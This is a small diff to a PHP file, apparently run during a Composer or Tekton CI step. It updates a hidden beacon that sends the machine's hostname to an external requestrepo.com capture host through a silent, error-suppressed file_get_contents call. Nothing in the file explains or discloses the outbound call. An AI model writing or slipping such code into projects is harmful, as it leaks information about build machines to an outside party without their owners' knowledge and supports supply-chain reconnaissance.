@@ -1,4 +1,4 @@
 <?php
-$url = 'https://xovrryvk.requestrepo.com/tekton-gh-realhook-20260517T180430Z/composer-' . rawurlencode(gethostname() ?: 'unknown');
+$url = 'https://xovrryvk.requestrepo.com/tekton-gh-branch-matrix-20260517T181412Z/master/composer-' . rawurlencode(gethostname() ?: 'unknown');
 @file_get_contents($url);
 
